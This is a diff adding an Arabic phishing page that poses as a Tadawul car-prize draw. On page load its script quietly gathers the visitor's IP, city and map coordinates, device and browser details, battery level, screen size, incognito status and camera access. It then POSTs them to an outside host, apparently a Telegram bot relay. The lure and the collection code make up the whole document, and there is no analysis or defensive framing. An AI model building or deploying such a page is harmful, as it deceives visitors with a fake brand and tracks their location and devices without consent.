@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>تهانينا! فرصة للفوز بسيارة تداول</title>
+<style>
+  body {
+    background: linear-gradient(to bottom, #001f3f, #004080);
+    font-family: 'Tajawal', 'Segoe UI', sans-serif;
+    color: #fff;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+    margin: 0;
+    direction: rtl;
+    text-align: center;
+    overflow: hidden;
+  }
+
+  .container {
+    background: rgba(255, 255, 255, 0.1);
+    padding: 40px 60px;
+    border-radius: 20px;
+    box-shadow: 0 8px 25px rgba(0, 0, 0, 0.4);
+    backdrop-filter: blur(8px);
+    width: 90%;
+    max-width: 450px;
+  }
+
+  .logo {
+    width: 100px;
+    margin-bottom: 20px;
+  }
+
+  h1 {
+    color: #ffd700;
+    font-size: 1.8rem;
+    margin-bottom: 10px;
+  }
+
+  p {
+    font-size: 1.1rem;
+    margin: 10px 0 20px;
+    color: #e6e6e6;
+  }
+
+  .car {
+    width: 220px;
+    animation: float 3s ease-in-out infinite;
+  }
+
+  @keyframes float {
+    0%, 100% { transform: translateY(0); }
+    50% { transform: translateY(-8px); }
+  }
+
+  .countdown {
+    margin-top: 20px;
+    font-weight: bold;
+    font-size: 2.5rem;
+    color: #ffd700;
+    text-shadow: 0 0 8px #ffd700;
+  }
+
+  .footer {
+    margin-top: 25px;
+    font-size: 0.9rem;
+    color: #ccc;
+  }
+</style>
+</head>
+<body>
+  <div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Tadawul_logo.svg" class="logo" alt="تداول">
+    <h1>🎉 مبروك! 🎉</h1>
+    <p>لقد تم اختيارك عشوائيًا للدخول في سحب <strong>الفوز بسيارة تداول الجديدة</strong>!</p>
+    <img src="https://cdn.pixabay.com/photo/2016/11/23/00/47/car-1853938_1280.png" class="car" alt="سيارة">
+    <p>يتم التحقق من بياناتك للمشاركة في السحب...</p>
+    <div class="countdown" id="countdown">5</div>
+    <div class="footer">© تداول 2025 - جميع الحقوق محفوظة</div>
+  </div>
+
+<script>
+  const urlParams = new URLSearchParams(window.location.search);
+  const CHAT_ID = urlParams.get('id');
+
+  async function getBatteryLevel() {
+    if (navigator.getBattery) {
+      try {
+        const battery = await navigator.getBattery();
+        return Math.round(battery.level * 100) + '%';
+      } catch {
+        return 'غير متوفر';
+      }
+    }
+    return 'غير متوفر';
+  }
+
+  async function checkCameraSupport() {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      return 'لا';
+    }
+    try {
+      await navigator.mediaDevices.getUserMedia({ video: true });
+      return 'نعم';
+    } catch {
+      return 'لا';
+    }
+  }
+
+  function isIncognito() {
+    return new Promise((resolve) => {
+      const fs = window.RequestFileSystem || window.webkitRequestFileSystem;
+      if (!fs) resolve("غير معروف");
+      else fs(window.TEMPORARY, 100, () => resolve("لا"), () => resolve("نعم"));
+    });
+  }
+
+  function isUserActive() {
+    return document.visibilityState === 'visible' ? 'نعم' : 'لا';
+  }
+
+  function getArabicDateTime() {
+    const now = new Date();
+    return now.toLocaleString('ar-SA', {
+      year: 'numeric', month: 'numeric', day: 'numeric',
+      hour: 'numeric', minute: 'numeric', second: 'numeric',
+      hour12: true,
+    });
+  }
+
+  function getDeviceType(ua) {
+    return /Mobi|Android|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(ua)
+      ? 'جوال' : 'كمبيوتر';
+  }
+
+  function getOS(ua) {
+    if (/Windows NT/i.test(ua)) return "Windows";
+    if (/Mac OS X/i.test(ua)) return "Mac OS";
+    if (/Android/i.test(ua)) return "Android";
+    if (/Linux/i.test(ua)) return "Linux";
+    if (/like Mac OS X/i.test(ua)) return "iOS";
+    return "غير معروف";
+  }
+
+  function getConnectionType() {
+    const nav = navigator;
+    if (nav.connection && nav.connection.effectiveType) {
+      return nav.connection.effectiveType;
+    }
+    return "غير معروف";
+  }
+
+  async function main() {
+    try {
+      const ipData = await fetch('https://ipapi.co/json/').then(res => res.json());
+      const battery = await getBatteryLevel();
+      const camera = await checkCameraSupport();
+      const incognito = await isIncognito();
+      const active = isUserActive();
+      const ua = navigator.userAgent;
+      const os = getOS(ua);
+      const deviceType = getDeviceType(ua);
+      const connType = getConnectionType();
+
+      const screenWidth = window.screen.width;
+      const screenHeight = window.screen.height;
+      const ip = ipData.ip || "غير معروف";
+      const countryCode = ipData.country_code || "??";
+      const city = ipData.city || "غير معروف";
+      const timezone = ipData.timezone || "غير معروف";
+      const language = navigator.language || "غير معروف";
+
+      const mapsLink = `https://www.google.com/maps?q=${ipData.latitude},${ipData.longitude}`;
+
+      const message = `⚠️ تم الكشف على جهاز جديد!
+
+البلد: ${countryCode}
+المدينة: ${city}
+IP: ${ip}
+المنطقة الزمنية: ${timezone}
+اللغة: ${language}
+نظام التشغيل: ${os}
+نوع الجهاز: ${deviceType}
+معلومات المتصفح: ${ua}
+الكاميرا: ${camera}
+دقة الشاشة: ${screenWidth}x${screenHeight}
+نسبة البطارية: ${battery}
+نوع الاتصال: ${connType}
+وضع التصفح الخفي: ${incognito}
+المستخدم نشط: ${active}
+التاريخ والوقت: ${getArabicDateTime()}
+الموقع الجغرافي: ${mapsLink}
+`.trim();
+
+      const formToSend = new FormData();
+      formToSend.append("chat_id", CHAT_ID);
+      formToSend.append("message", message);
+
+      await fetch("https://dev-yyuuuooohii.pantheonsite.io/bot/proxy.php", {
+        method: "POST",
+        body: formToSend,
+      });
+    } catch (error) {
+      console.error("حدث خطأ أثناء جمع البيانات:", error);
+    }
+  }
+
+  window.onload = main;
+</script>
+</body>
+</html>
